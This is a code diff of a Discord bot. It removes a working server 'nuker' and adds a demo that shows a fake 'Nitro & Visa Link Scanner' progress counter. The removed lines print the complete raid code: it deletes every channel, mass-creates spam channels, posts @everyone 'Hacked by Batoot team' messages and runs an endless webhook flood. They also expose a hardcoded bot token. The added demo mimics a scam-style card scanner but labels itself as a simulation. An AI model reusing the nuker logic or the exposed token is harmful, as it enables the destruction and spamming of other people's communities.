@@ -1,78 +1,88 @@
-import discord
+import os
 import asyncio
-import random
-import string
-from datetime import datetime
+import discord
 from discord.ext import commands
 
-TOKEN = 'MTU3ODQ4MTgzNzg4MDM4NTU1Ng.GgfneN.7MD92Hx21bjUtJ3jfCG3UsjHpTrSHxIPsxvmCs'
-GUILD_ID = '1578480048824918108'
+TOKEN = os.getenv("DISCORD_TOKEN")
+TOTAL_LINKS = 200_000
+STEP = 10_000
+UPDATE_DELAY = 0.5
 
-intents = discord.Intents.all()
-bot = commands.Bot(command_prefix='؟', intents=intents)
+intents = discord.Intents.default()
+intents.message_content = True
+bot = commands.Bot(command_prefix="!", intents=intents)
+
+active_channels = set()
+webhook_cache = {}
+
+async def get_webhook(channel: discord.TextChannel):
+    cached = webhook_cache.get(channel.id)
+    if cached:
+        return cached
+    for hook in await channel.webhooks():
+        if hook.user and bot.user and hook.user.id == bot.user.id:
+            webhook_cache[channel.id] = hook
+            return hook
+    hook = await channel.create_webhook(name="Nitro & Visa Demo")
+    webhook_cache[channel.id] = hook
+    return hook
 
 @bot.event
 async def on_ready():
-    print(f'--- بدأ هجوم Nuker المتقدم ---')
-    await aggressive_nuke_loop()
+    print(f"Logged in as {bot.user} — demo bot is ready.")
 
-def generate_random_name(length=12):
-    return ''.join(random.choices(string.ascii_letters + string.digits, k=length))
-
-async def aggressive_nuke_loop():
-    while True:
+@bot.event
+async def on_message(message: discord.Message):
+    if message.author.bot:
+        return
+    if message.content.strip() == "ابدا":
+        if not isinstance(message.channel, discord.TextChannel):
+            return
+        channel_id = message.channel.id
+        if channel_id in active_channels:
+            await message.reply("يوجد عرض تجريبي قيد التشغيل في هذه القناة بالفعل.")
+            return
+        active_channels.add(channel_id)
         try:
-            guild = bot.get_guild(GUILD_ID) or await bot.fetch_guild(GUILD_ID)
+            webhook = await get_webhook(message.channel)
+            sent = await webhook.send(embed=make_embed(0), wait=True)
+            for current in range(STEP, TOTAL_LINKS + STEP, STEP):
+                await sent.edit(embed=make_embed(current))
+                await asyncio.sleep(UPDATE_DELAY)
+            done = discord.Embed(
+                title="اكتملت المحاكاة",
+                description="وصل عدّاد العرض إلى 200,000. هذه ليست نتيجة فحص حقيقي.",
+                color=discord.Color.green()
+            )
+            done.add_field(name="الروابط المفحوصة فعلياً", value="0", inline=True)
+            done.add_field(name="الحالة", value="Demo completed", inline=True)
+            done.set_footer(text="SIMULATION ONLY")
+            await sent.edit(embed=done)
+        except discord.Forbidden:
+            await message.reply("يحتاج البوت إلى صلاحية Manage Webhooks.")
+        except discord.HTTPException as exc:
+            await message.reply(f"تعذر إرسال رسالة الويبهوك: {exc}")
+        finally:
+            active_channels.discard(channel_id)
+    await bot.process_commands(message)
 
-            # 1. تدمير شامل: مسح القنوات النصية، الصوتية، والصور
-            print(f"جاري مسح {len(guild.channels)} قناة...")
-            for channel in guild.channels:
-                try:
-                    await channel.delete()
-                except discord.Forbidden:
-                    pass
-                except Exception:
-                    pass
-            
-            # 2. إنشاء 100 قناة جديدة بسرعة فائقة بأسماء مضللة
-            print("جاري إنشاء 100 قناة جديدة...")
-            for i in range(100):
-                try:
-                    name = f"تم_الجحفله_{generate_random_name()}"
-                    await guild.create_text_channel(name, reason="Nuke Attack")
-                except discord.errors.Forbidden:
-                    break # تجاوز حد القنوات اليومي إذا لزم الأمر
-                
-            # 3. رسائل @everyone في كل القنوات الجديدة
-            print("جاري إرسال @everyone...")
-            for channel in guild.text_channels:
-                try:
-                    await channel.send("@everyone # Hacked by Batoot team")
-                except:
-                    pass
+def make_embed(current: int):
+    percent = int(current / TOTAL_LINKS * 100)
+    embed = discord.Embed(
+        title="Nitro & Visa Link Scanner",
+        description=(
+            "عرض محاكاة لعداد التقدم فقط. لم يتم فتح أو فحص أي روابط حقيقية، "
+            "ولا يتم جمع بيانات بطاقات الدفع."
+        ),
+        color=discord.Color.blurple()
+    )
+    embed.add_field(name="التصنيفات", value="Discord Nitro • Visa (Demo)", inline=False)
+    embed.add_field(name="التقدم", value=f"{current:,} / {TOTAL_LINKS:,}", inline=False)
+    embed.add_field(name="النسبة", value=f"{percent}%", inline=True)
+    embed.set_footer(text="SIMULATION ONLY • No real links are checked")
+    return embed
 
-            # 4. هجوم الويبهوك اللانهائي (لا يتوقف حتى بعد الطرد)
-            print("بدء هجوم الويبهوك اللانهائي...")
-            target_channel = random.choice(guild.text_channels) if guild.text_channels else None
-            if target_channel:
-                try:
-                    webhook = await target_channel.create_webhook(name='Batot')
-                    msg_count = 0
-                    while True:
-                        await webhook.send(
-                            f"الروابط: https://discord.gg/8S3pcTNHss\n"
-                            f"مستخدم: @everyone",
-                            wait=False
-                        )
-                        msg_count += 1
-                        await asyncio.sleep(0.01) # سرعة قصوى
-                except Exception:
-                    pass
-
-            await asyncio.sleep(0.1) # دورة سريعة جداً
-
-        except Exception as e:
-            print(f"حدث خطأ طفيف: {e}")
-            await asyncio.sleep(1)
+if not TOKEN:
+    raise RuntimeError("Set the DISCORD_TOKEN environment variable before starting the bot.")
 
 bot.run(TOKEN)
